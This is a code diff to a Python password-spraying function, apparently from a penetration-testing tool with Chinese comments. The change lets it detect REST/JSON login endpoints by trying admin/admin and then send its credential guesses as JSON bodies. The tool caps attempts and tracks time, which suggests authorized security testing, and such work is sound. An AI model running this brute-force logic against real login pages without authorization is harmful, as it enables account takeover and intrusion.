@@ -479,7 +479,7 @@ def spray(
     result: Dict[str, Any] = {
         "ok": bool(url), "url": url, "method": method, "session": session,
         "found": False, "stop": "", "attempts": 0, "hit": {},
-        "tried": [], "note": "", "probe": "", "evidence": "",
+        "tried": [], "note": "", "probe": "", "evidence": "", "json_body": False,
     }
     if not url:
         result["note"] = "未提供登录口 URL"
@@ -510,13 +510,29 @@ def spray(
 
     # 路由兜底挑出来的"登录口"未必真是表单页：GET 回来既没有密码输入框、又没有
     # 任何登录语义，就先别打（比盲试 900 组有价值）。表单来源的登录口不在此列。
+    _is_json_login = False
     if (str(target.get("source") or "") == "route" and not target.get("fields")
             and not _LOGIN_FORM_RE.search(base_text)
             and not _LOGIN_HINT_RE.search(base_text)):
-        result.update(stop="unreachable",
-                      note="该路径不是登录表单（响应里没有密码输入框、也没有登录语义），"
-                           "未发起爆破；请先用 http_request/browser 看清登录接口的真实字段")
-        return result
+        # REST/JSON 登录口：按 username/password 约定探一次，避免"0 次尝试就报 unreachable"
+        try:
+            _probe = client.request(method, url, json_body={uf: "admin", pf: "admin"},
+                                    session=session, follow=False, label="cred_spray_probe")
+            _pt = _text(_probe)
+            _ps = int(_probe.get("status") or 0)
+            _hdr = (_probe.get("headers") if isinstance(_probe, dict) else None) or {}
+            _ct = str(_hdr.get("content-type") or "") if isinstance(_hdr, dict) else ""
+            _jsonish = ("json" in _ct.lower()) or _pt.strip().startswith("{")
+            if _ps in (200, 201, 202, 302) and _jsonish and not _LOGIN_FORM_RE.search(_pt):
+                _is_json_login = True
+                result["json_body"] = True
+        except Exception:  # noqa: BLE001
+            pass
+        if not _is_json_login:
+            result.update(stop="unreachable",
+                          note="该路径不是登录表单（响应里没有密码输入框、也没有登录语义），"
+                               "未发起爆破；请先用 http_request/browser 看清登录接口的真实字段")
+            return result
 
     total = max(1, min(int(max_attempts or 50), _HARD_MAX))
     if delay and float(delay) * total > _TIME_BUDGET:
@@ -530,8 +546,12 @@ def spray(
         attempts += 1
         data = {uf: user, pf: pwd}
         try:
-            r = client.request(method, url, data=data, session=session, follow=False,
-                               label="cred_spray")
+            if _is_json_login:
+                r = client.request(method, url, json_body=data, session=session,
+                                   follow=False, label="cred_spray")
+            else:
+                r = client.request(method, url, data=data, session=session, follow=False,
+                                   label="cred_spray")
         except Exception as e:  # noqa: BLE001
             result["tried"].append({"user": user, "pass": pwd, "error": str(e)[:120]})
             result["request_errors"] = int(result.get("request_errors") or 0) + 1
